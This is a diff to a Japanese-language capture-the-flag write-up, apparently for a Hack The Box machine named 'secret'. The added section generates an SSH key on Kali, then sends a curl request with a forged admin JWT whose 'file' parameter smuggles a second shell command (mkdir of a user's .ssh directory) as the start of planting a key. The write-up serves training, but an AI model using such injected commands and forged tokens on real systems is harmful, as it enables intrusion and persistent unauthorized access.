@@ -201,7 +201,21 @@ $  curl  -X GET -H 'Content-Type: application/json' \
 "                                                                                                                    
 ```
 
+### SSHを張る
 
+kaliでSSH公開鍵・秘密鍵を作って、
+サーバに公開鍵を持って行って繋げる
+
+鍵を作る。
+```
+// kali
+$ ssh-keygen -t rsa -b 4096 -f secret.htb
+$ export PUBLIC_KEY=$(cat secret.htb.pub)
+
+$  curl  -X GET -H 'Content-Type: application/json' \
+-H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InlhbWFkYUBkYXNpdGgud29ya3MiLCJpYXQiOjE2NDI5MTk0MjV9.GkxnF5HsyfiSXvL_XoqQ0_fg5AAB7EuzGuFPKrkQ6n0' \
+'http://secret.htb:3000/api/logs?file=hoge.txt;mkdir+/home/dasith/.ssh' | sed 's/\\n/\n/g'
+```
 
 ## 管理者権限を取得
 
